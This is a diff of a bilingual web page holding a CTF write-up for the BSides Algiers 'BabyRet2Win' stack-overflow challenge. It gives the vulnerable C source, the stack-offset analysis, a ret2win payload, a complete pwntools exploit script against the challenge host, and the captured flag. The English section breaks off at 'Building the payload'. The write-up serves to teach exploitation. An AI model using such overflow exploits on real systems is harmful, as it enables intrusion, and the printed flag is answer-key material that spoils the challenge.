@@ -79,9 +79,10 @@
         <a class="kicker-pill event-pill" href="../events/bsides-2k26.html">BSides Algiers 2k26</a>
       </div>
       <h1>BabyRet2Win</h1>
-      <p class="article-deck">Le grand classique : une fonction win() jamais appelée, un buffer de 32 octets, et un gadget ret pour l&#x27;alignement.</p>
+      <p class="article-deck" data-lang-deck="fr">Le grand classique : une fonction win() jamais appelée, un buffer de 32 octets, et un gadget ret pour l&#x27;alignement.</p>
+      <p class="article-deck" data-lang-deck="en" hidden>The code in main.c boils down to two functions:</p>
       <div class="article-meta">
-        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>4 min read</span>
+        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>5 min read</span>
         
         <span class="status status-solved"><span class="status-dot"></span>Flag captured</span>
       </div>
@@ -93,15 +94,14 @@
 <aside class="article-side" aria-label="Table of contents">
   <div class="toc-card">
     <div class="toc-head"><span class="toc-dot"></span> On this page</div>
-    <ul class="toc-list"><li><a href="#1-contexte-et-enonce">1. Contexte et énoncé</a></li><li><a href="#2-analyse-du-code-et-du-binaire">2. Analyse du code et du binaire</a></li><li><a href="#3-exploitation">3. Exploitation</a></li><li><a href="#4-pourquoi-ca-marche">4. Pourquoi ça marche</a></li><li><a href="#5-pieges-de-debutant">5. Pièges de débutant</a></li><li><a href="#6-fichiers-produits">6. Fichiers produits</a></li></ul>
-    <a class="toc-top" href="#top">Back to top ↑</a>
+    <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#un-binaire-une-fonction-win-que-personne-nappelle">Un binaire, une fonction win que personne n&rsquo;appelle</a></li><li><a href="#ou-se-trouve-exactement-le-debordement">Où se trouve exactement le débordement</a></li><li><a href="#construire-le-payload">Construire le payload</a></li><li><a href="#le-script-dexploitation">Le script d&rsquo;exploitation</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-a-binary-and-a-win-function-nobody-calls">A binary, and a win function nobody calls</a></li><li><a href="#en-where-exactly-the-overflow-lands">Where exactly the overflow lands</a></li><li><a href="#en-building-the-payload">Building the payload</a></li><li><a href="#en-the-exploit-script">The exploit script</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div>
   </div>
 </aside>
     <article class="prose" id="article">
       
 <details class="toc-mobile">
   <summary><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg> On this page</summary>
-  <ul class="toc-list"><li><a href="#1-contexte-et-enonce">1. Contexte et énoncé</a></li><li><a href="#2-analyse-du-code-et-du-binaire">2. Analyse du code et du binaire</a></li><li><a href="#3-exploitation">3. Exploitation</a></li><li><a href="#4-pourquoi-ca-marche">4. Pourquoi ça marche</a></li><li><a href="#5-pieges-de-debutant">5. Pièges de débutant</a></li><li><a href="#6-fichiers-produits">6. Fichiers produits</a></li></ul>
+  <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#un-binaire-une-fonction-win-que-personne-nappelle">Un binaire, une fonction win que personne n&rsquo;appelle</a></li><li><a href="#ou-se-trouve-exactement-le-debordement">Où se trouve exactement le débordement</a></li><li><a href="#construire-le-payload">Construire le payload</a></li><li><a href="#le-script-dexploitation">Le script d&rsquo;exploitation</a></li></ul></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-a-binary-and-a-win-function-nobody-calls">A binary, and a win function nobody calls</a></li><li><a href="#en-where-exactly-the-overflow-lands">Where exactly the overflow lands</a></li><li><a href="#en-building-the-payload">Building the payload</a></li><li><a href="#en-the-exploit-script">The exploit script</a></li></ul></div>
 </details>
       
 <div class="flag-panel is-solved">
@@ -111,19 +111,13 @@
     <button class="flag-copy" type="button" data-copy="shellmates{r3turn_t0_s3nd3r_r3turn_t0_w1n}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a1 1 0 0 1-1-1V4a1 1 0 0 1 1-1h10a1 1 0 0 1 1 1v1"/></svg> copy</button>
   </div>
 </div>
-      <div class="article-body">
-      <ul>
-<li><strong>ID :</strong> 80</li>
-<li><strong>Type :</strong> dynamic</li>
-</ul>
-<h2 id="1-contexte-et-enonce">1. Contexte et énoncé</h2>
+      <div class="article-body" data-lang-body="fr">
 <blockquote>
 <p>There is a function that gives you the flag. Nobody calls it.</p>
 </blockquote>
-<p>C&rsquo;est le grand classique du <strong>ret2win</strong> : une fonction <code>win()</code> existe dans le
-binaire et affiche le flag, mais aucun chemin normal ne l&rsquo;appelle. Il va
-falloir détourner l&rsquo;adresse de retour d&rsquo;une fonction vulnérable.</p>
-<h2 id="2-analyse-du-code-et-du-binaire">2. Analyse du code et du binaire</h2>
+<p><strong>BabyRet2Win</strong> (id 80, catégorie warmup) est un challenge pwn dynamique accessible via <code>nc warmup-baby-ret2win.challenges.bsides.shellmates.club 12004</code>. On nous fournit <code>dist.zip</code>, qui contient <code>main.c</code>, un <code>Dockerfile</code> et le binaire <code>chall</code>. L&rsquo;énoncé résume parfaitement la situation : une fonction <code>win()</code> existe dans le binaire et affiche le flag, mais aucun chemin normal ne l&rsquo;appelle. C&rsquo;est le grand classique du <strong>ret2win</strong> : il va falloir détourner l&rsquo;adresse de retour d&rsquo;une fonction vulnérable pour sauter dans <code>win()</code>.</p>
+<h2 id="un-binaire-une-fonction-win-que-personne-nappelle">Un binaire, une fonction win que personne n&rsquo;appelle</h2>
+<p>Le code fourni dans <code>main.c</code> tient en deux fonctions :</p>
 <div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="k">static</span><span class="w"> </span><span class="kt">void</span><span class="w"> </span><span class="nf">win</span><span class="p">(</span><span class="kt">void</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
 <span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="n">buf</span><span class="p">[</span><span class="mi">128</span><span class="p">];</span>
 <span class="w">    </span><span class="kt">int</span><span class="w"> </span><span class="n">fd</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">open</span><span class="p">(</span><span class="s">&quot;flag.txt&quot;</span><span class="p">,</span><span class="w"> </span><span class="n">O_RDONLY</span><span class="p">);</span>
@@ -138,79 +132,168 @@ falloir détourner l&rsquo;adresse de retour d&rsquo;une fonction vulnérable.</
 <span class="w">    </span><span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">name</span><span class="p">,</span><span class="w"> </span><span class="mh">0x100</span><span class="p">);</span>
 <span class="w">    </span><span class="n">puts</span><span class="p">(</span><span class="s">&quot;Bye.&quot;</span><span class="p">);</span>
 <span class="p">}</span></code></pre></div>
-<p><code>name</code> fait 32 octets et <code>read</code> en lit jusqu&rsquo;à <code>0x100</code> : débordement de pile
-direct.</p>
-<p>Avec <code>checksec</code> :</p>
+<p><code>name</code> fait 32 octets et <code>read</code> en lit jusqu&rsquo;à <code>0x100</code> : le débordement de pile est direct et sans détour. <code>win()</code>, elle, ouvre <code>flag.txt</code>, lit son contenu et l&rsquo;écrit sur la sortie standard avant de quitter proprement. Il n&rsquo;y a donc pas besoin de construire un <code>system("/bin/sh")</code> ni de fuiter une adresse libc : il suffit de faire sauter l&rsquo;exécution dans <code>win()</code>.</p>
+<p>Je vérifie les protections du binaire avec <code>checksec</code> :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>RELRO: Partial RELRO
 Stack: No canary found
 NX: Enabled
 PIE: No PIE (0x400000)</code></pre></div>
-<p>Le binaire n&rsquo;est <strong>pas PIE</strong> : les adresses sont fixes. On récupère facilement
-celles de <code>win</code> et d&rsquo;un gadget <code>ret</code> :</p>
+<p>Le point décisif est <strong>No PIE</strong> : les adresses du binaire sont fixes, et l&rsquo;on peut appeler <code>win</code> directement sans avoir à contourner l&rsquo;ASLR. Pas de canary non plus, donc aucune valeur à fuiter avant d&rsquo;écraser la pile.</p>
+<h2 id="ou-se-trouve-exactement-le-debordement">Où se trouve exactement le débordement</h2>
+<p>Je récupère les adresses des fonctions avec <code>nm</code> :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ nm -n chall | grep -E &#39; win| vuln| main&#39;
 00000000004011f6 t win
 0000000000401267 t vuln
-00000000004012af T main
-
-$ objdump -d -M intel chall | sed -n &#39;/&lt;vuln&gt;:/,/&lt;main&gt;:/p&#39;</code></pre></div>
-<p>La fonction <code>vuln</code> réserve <code>0x20</code> octets pour <code>name</code> (<code>sub rsp,0x20</code>), puis
-<code>read</code> lit dans <code>[rbp-0x20]</code>. Le layout de la pile est donc :</p>
+00000000004012af T main</code></pre></div>
+<p>Puis je désassemble <code>vuln</code> pour confirmer la taille du buffer :</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>objdump<span class="w"> </span>-d<span class="w"> </span>-M<span class="w"> </span>intel<span class="w"> </span>chall<span class="w"> </span><span class="p">|</span><span class="w"> </span>sed<span class="w"> </span>-n<span class="w"> </span><span class="s1">&#39;/&lt;vuln&gt;:/,/&lt;main&gt;:/p&#39;</span></code></pre></div>
+<p>La fonction <code>vuln</code> réserve <code>0x20</code> octets pour <code>name</code> (<code>sub rsp,0x20</code>), puis <code>read</code> lit dans <code>[rbp-0x20]</code>. Le layout de la pile est donc :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>rbp-0x20  [ name (32 octets)           ]
 rbp       [ saved rbp (8 octets)       ]
 rbp+0x8   [ adresse de retour (8 octets) ]</code></pre></div>
-<p>Il faut donc <strong>40 octets</strong> pour atteindre l&rsquo;adresse de retour : 32 pour <code>name</code>
-+ 8 pour le <code>saved rbp</code>.</p>
+<p>Il faut donc <strong>40 octets</strong> pour atteindre l&rsquo;adresse de retour : 32 pour remplir <code>name</code>, plus 8 pour écraser le <code>saved rbp</code>. C&rsquo;est le genre d&rsquo;erreur classique que de s&rsquo;arrêter à 32 et de voir le programme planter sur un <code>rbp</code> corrompu plutôt que dans <code>win</code>.</p>
 <p><img loading="lazy" decoding="async" alt="Ghidra — décompilation de la fonction win()" src="../assets/img/bsides/ghidra-babyret2win.png"></p>
 <p><em>Capture Ghidra : la fonction <code>win()</code> ouvre <code>flag.txt</code> et l&rsquo;envoie sur stdout — il faut donc y sauter.</em></p>
-<h2 id="3-exploitation">3. Exploitation</h2>
-<p>On écrase l&rsquo;adresse de retour par celle de <code>win</code> (<code>0x4011f6</code>). On ajoute
-souvent un gadget <code>ret</code> (<code>0x40101a</code>) avant <code>win</code> pour respecter l&rsquo;alignement
-de la pile sur 16 octets ; ici, le test local montre que les deux fonctionnent,
-mais le gadget <code>ret</code> est une bonne habitude car certaines fonctions libc
-utilisent des instructions <code>movaps</code> qui plantent si <code>rsp</code> n&rsquo;est pas aligné.</p>
-<p>Payload :</p>
+<h2 id="construire-le-payload">Construire le payload</h2>
+<p>J&rsquo;écrase l&rsquo;adresse de retour par celle de <code>win</code> (<code>0x4011f6</code>). J&rsquo;ajoute aussi un gadget <code>ret</code> (<code>0x40101a</code>) avant <code>win</code> pour respecter l&rsquo;alignement de la pile sur 16 octets. Ici, le test local montre que les deux fonctionnent, mais le gadget <code>ret</code> est une bonne habitude : certaines fonctions libc utilisent des instructions <code>movaps</code> qui plantent si <code>rsp</code> n&rsquo;est pas aligné au moment de l&rsquo;appel.</p>
+<p>Le payload ressemble donc à ceci :</p>
 <div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mi">32</span>            <span class="c1"># remplit name</span>
 <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>             <span class="c1"># saved rbp (valeur arbitraire)</span>
 <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">ret_gadget</span><span class="p">)</span>    <span class="c1"># alignement optionnel</span>
 <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">win</span><span class="p">)</span>           <span class="c1"># adresse de retour -&gt; win()</span></code></pre></div>
-<p>Script complet (<code>challenges/warmup/babyret2win/solve.py</code>) :</p>
-<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<p>Concrètement, <code>vuln</code> termine par <code>leave</code> puis <code>ret</code>. Le <code>leave</code> restaure <code>rbp</code> et replace <code>rsp</code>, puis le <code>ret</code> dépile l&rsquo;adresse située à <code>rbp+8</code> et saute dessus. Comme cette adresse a été remplacée par celle de <code>win</code>, le flot d&rsquo;exécution part directement dans <code>win</code>, qui ouvre <code>flag.txt</code> et l&rsquo;écrit sur la sortie standard. Le <code>ret</code> supplémentaire ne fait que dépiler un mot de plus avant d&rsquo;entrer dans <code>win</code>, ce qui ajuste l&rsquo;alignement de la pile.</p>
+<h2 id="le-script-dexploitation">Le script d&rsquo;exploitation</h2>
+<p>Le script <code>challenges/warmup/babyret2win/solve.py</code> automatise l&rsquo;exploit. Il accepte l&rsquo;argument <code>local</code> pour lancer le binaire fourni dans le dossier, sinon il se connecte au service distant. Les adresses de <code>win</code> et du gadget <code>ret</code> sont résolues directement depuis l&rsquo;ELF, puis le payload est envoyé après le prompt <code>Name:</code>.</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span><span class="o">,</span><span class="w"> </span><span class="nn">os</span>
 
-<span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s2">&quot;./chall&quot;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
-<span class="n">win</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">symbols</span><span class="p">[</span><span class="s2">&quot;win&quot;</span><span class="p">]</span>          <span class="c1"># 0x4011f6</span>
-<span class="n">ret</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="n">asm</span><span class="p">(</span><span class="s2">&quot;ret&quot;</span><span class="p">)))</span> <span class="c1"># 0x40101a</span>
+<span class="n">context</span><span class="o">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="s1">&#39;info&#39;</span>
 
-<span class="n">p</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="s2">&quot;warmup-baby-ret2win.challenges.bsides.shellmates.club&quot;</span><span class="p">,</span> <span class="mi">12004</span><span class="p">)</span>
-<span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;Name: &quot;</span><span class="p">)</span>
-<span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mi">40</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">ret</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">win</span><span class="p">))</span>
-<span class="nb">print</span><span class="p">(</span><span class="n">p</span><span class="o">.</span><span class="n">recvall</span><span class="p">(</span><span class="n">timeout</span><span class="o">=</span><span class="mi">5</span><span class="p">)</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="n">errors</span><span class="o">=</span><span class="s2">&quot;replace&quot;</span><span class="p">))</span></code></pre></div>
-<p>Sortie contre le service distant :</p>
+<span class="n">os</span><span class="o">.</span><span class="n">chdir</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">dirname</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">abspath</span><span class="p">(</span><span class="vm">__file__</span><span class="p">)))</span>
+<span class="n">HOST</span> <span class="o">=</span> <span class="s2">&quot;warmup-baby-ret2win.challenges.bsides.shellmates.club&quot;</span>
+<span class="n">PORT</span> <span class="o">=</span> <span class="mi">12004</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="n">local</span> <span class="o">=</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">1</span> <span class="ow">and</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="o">==</span> <span class="s2">&quot;local&quot;</span>
+    <span class="n">binpath</span> <span class="o">=</span> <span class="s2">&quot;./chall&quot;</span> <span class="k">if</span> <span class="n">local</span> <span class="k">else</span> <span class="kc">None</span>
+    <span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s2">&quot;./chall&quot;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+    <span class="n">win</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">symbols</span><span class="p">[</span><span class="s2">&quot;win&quot;</span><span class="p">]</span>
+    <span class="n">ret</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="n">asm</span><span class="p">(</span><span class="s2">&quot;ret&quot;</span><span class="p">)))</span>
+    <span class="k">if</span> <span class="n">local</span><span class="p">:</span>
+        <span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="s2">&quot;./chall&quot;</span><span class="p">)</span>
+    <span class="k">else</span><span class="p">:</span>
+        <span class="n">p</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="n">HOST</span><span class="p">,</span> <span class="n">PORT</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;Name: &quot;</span><span class="p">)</span>
+    <span class="c1"># name[32] (rbp-0x20), saved rbp 8 octets, puis adresse de retour</span>
+    <span class="c1"># ret supplémentaire pour aligner la pile (ABI x86-64) avant win</span>
+    <span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mi">40</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">ret</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">win</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+    <span class="n">out</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvall</span><span class="p">(</span><span class="n">timeout</span><span class="o">=</span><span class="mi">5</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="n">out</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="n">errors</span><span class="o">=</span><span class="s2">&quot;replace&quot;</span><span class="p">))</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">rb</span><span class="s2">&quot;shellmates\{[^}]+\}&quot;</span><span class="p">,</span> <span class="n">out</span><span class="p">)</span>
+    <span class="k">if</span> <span class="n">m</span><span class="p">:</span>
+        <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;FLAG:&quot;</span><span class="p">,</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">())</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">&quot;__main__&quot;</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">()</span></code></pre></div>
+<p>Une fois lancé contre le service distant, le script envoie les 40 octets de remplissage suivis du gadget <code>ret</code> et de l&rsquo;adresse de <code>win</code>. La sortie attendue est :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>Bye.
 shellmates{r3turn_t0_s3nd3r_r3turn_t0_w1n}</code></pre></div>
-<h2 id="4-pourquoi-ca-marche">4. Pourquoi ça marche</h2>
-<p>Quand <code>vuln</code> arrive à sa fin, elle exécute <code>leave</code> (qui restaure <code>rbp</code> et
-remet <code>rsp</code> au bon endroit) puis <code>ret</code>. Le <code>ret</code> dépile l&rsquo;adresse de retour
-située à <code>rbp+8</code> et saute dessus. Comme on a remplacé cette adresse par
-<code>win</code>, le flot d&rsquo;exécution part dans <code>win</code>, qui ouvre <code>flag.txt</code> et l&rsquo;écrit
-sur la sortie standard. Le <code>ret</code> supplémentaire ne fait que dépiler un mot
-de plus avant d&rsquo;entrer dans <code>win</code>, ce qui ajuste l&rsquo;alignement.</p>
-<h2 id="5-pieges-de-debutant">5. Pièges de débutant</h2>
-<ul>
-<li><strong>Se tromper d&rsquo;offset.</strong> Le <code>saved rbp</code> fait 8 octets : l&rsquo;offset jusqu&rsquo;à
-  l&rsquo;adresse de retour est 32 + 8 = 40, pas 32.</li>
-<li><strong>Oublier que le binaire pourrait être PIE.</strong> Ici, heureusement, <code>No PIE</code>
-  est explicitement compilé (<code>gcc -no-pie</code>) ; sinon il aurait fallu un leak.</li>
-<li><strong>Négliger l&rsquo;alignement de la pile.</strong> Un exploit qui marche avec <code>win</code> peut
-  planter dès qu&rsquo;on ajoute un <code>ret</code> de trop ou pas assez ; tester en local
-  avec le même binaire que le service permet de vérifier.</li>
-<li><strong>Chercher un <code>system("/bin/sh")</code>.</strong> Ce n&rsquo;est pas nécessaire : <code>win</code> fait
-  déjà tout le travail.</li>
-</ul>
-<h2 id="6-fichiers-produits">6. Fichiers produits</h2>
-<ul>
-<li><code>challenges/warmup/babyret2win/solve.py</code> — exploit testé contre le service distant</li>
-<li><code>challenges/warmup/babyret2win/chall</code> — binaire extrait de <code>dist.zip</code></li>
-</ul>
+<p>Le flag récupéré est donc :</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{r3turn_t0_s3nd3r_r3turn_t0_w1n}</code></pre></div>
+      </div>
+      <div class="article-body" data-lang-body="en" hidden>
+<blockquote>
+<p>There is a function that gives you the flag. Nobody calls it.</p>
+</blockquote>
+<p><strong>BabyRet2Win</strong> (id 80, warmup category) is a dynamic pwn challenge reachable at <code>nc warmup-baby-ret2win.challenges.bsides.shellmates.club 12004</code>. We are given <code>dist.zip</code>, which contains <code>main.c</code>, a <code>Dockerfile</code> and the <code>chall</code> binary. The description sums up the situation perfectly: a <code>win()</code> function exists in the binary and prints the flag, but no normal code path calls it. This is the classic <strong>ret2win</strong>: we need to hijack the return address of a vulnerable function to jump into <code>win()</code>.</p>
+<h2 id="en-a-binary-and-a-win-function-nobody-calls">A binary, and a win function nobody calls</h2>
+<p>The code in <code>main.c</code> boils down to two functions:</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="k">static</span><span class="w"> </span><span class="kt">void</span><span class="w"> </span><span class="nf">win</span><span class="p">(</span><span class="kt">void</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="n">buf</span><span class="p">[</span><span class="mi">128</span><span class="p">];</span>
+<span class="w">    </span><span class="kt">int</span><span class="w"> </span><span class="n">fd</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">open</span><span class="p">(</span><span class="s">&quot;flag.txt&quot;</span><span class="p">,</span><span class="w"> </span><span class="n">O_RDONLY</span><span class="p">);</span>
+<span class="w">    </span><span class="kt">ssize_t</span><span class="w"> </span><span class="n">n</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">read</span><span class="p">(</span><span class="n">fd</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">,</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">buf</span><span class="p">));</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">n</span><span class="w"> </span><span class="o">&gt;</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="n">write</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">,</span><span class="w"> </span><span class="n">n</span><span class="p">);</span>
+<span class="w">    </span><span class="n">_exit</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="k">static</span><span class="w"> </span><span class="kt">void</span><span class="w"> </span><span class="nf">vuln</span><span class="p">(</span><span class="kt">void</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="n">name</span><span class="p">[</span><span class="mi">32</span><span class="p">];</span>
+<span class="w">    </span><span class="n">printf</span><span class="p">(</span><span class="s">&quot;Name: &quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">name</span><span class="p">,</span><span class="w"> </span><span class="mh">0x100</span><span class="p">);</span>
+<span class="w">    </span><span class="n">puts</span><span class="p">(</span><span class="s">&quot;Bye.&quot;</span><span class="p">);</span>
+<span class="p">}</span></code></pre></div>
+<p><code>name</code> is 32 bytes and <code>read</code> reads up to <code>0x100</code>: the stack overflow is immediate and straightforward. <code>win()</code>, meanwhile, opens <code>flag.txt</code>, reads its contents and writes them to stdout before exiting cleanly. So there is no need to build a <code>system("/bin/sh")</code> or leak a libc address: we just have to redirect execution into <code>win()</code>.</p>
+<p>I check the binary&rsquo;s protections with <code>checksec</code>:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>RELRO: Partial RELRO
+Stack: No canary found
+NX: Enabled
+PIE: No PIE (0x400000)</code></pre></div>
+<p>The decisive point is <strong>No PIE</strong>: binary addresses are fixed, so we can call <code>win</code> directly without dealing with ASLR. There is no canary either, so there is no value to leak before overwriting the stack.</p>
+<h2 id="en-where-exactly-the-overflow-lands">Where exactly the overflow lands</h2>
+<p>I get the function addresses with <code>nm</code>:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ nm -n chall | grep -E &#39; win| vuln| main&#39;
+00000000004011f6 t win
+0000000000401267 t vuln
+00000000004012af T main</code></pre></div>
+<p>Then I disassemble <code>vuln</code> to confirm the buffer size:</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>objdump<span class="w"> </span>-d<span class="w"> </span>-M<span class="w"> </span>intel<span class="w"> </span>chall<span class="w"> </span><span class="p">|</span><span class="w"> </span>sed<span class="w"> </span>-n<span class="w"> </span><span class="s1">&#39;/&lt;vuln&gt;:/,/&lt;main&gt;:/p&#39;</span></code></pre></div>
+<p>Function <code>vuln</code> reserves <code>0x20</code> bytes for <code>name</code> (<code>sub rsp,0x20</code>), then <code>read</code> writes into <code>[rbp-0x20]</code>. The stack layout is therefore:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>rbp-0x20  [ name (32 bytes)             ]
+rbp       [ saved rbp (8 bytes)         ]
+rbp+0x8   [ return address (8 bytes)    ]</code></pre></div>
+<p>So it takes <strong>40 bytes</strong> to reach the return address: 32 to fill <code>name</code>, plus 8 to overwrite the saved <code>rbp</code>. A classic mistake is to stop at 32 and watch the program crash on a corrupted <code>rbp</code> instead of landing in <code>win</code>.</p>
+<p><img loading="lazy" decoding="async" alt="Ghidra — decompilation of the win() function" src="../assets/img/bsides/ghidra-babyret2win.png"></p>
+<p><em>Ghidra capture: <code>win()</code> opens <code>flag.txt</code> and sends it to stdout — that is where we need to jump.</em></p>
+<h2 id="en-building-the-payload">Building the payload</h2>
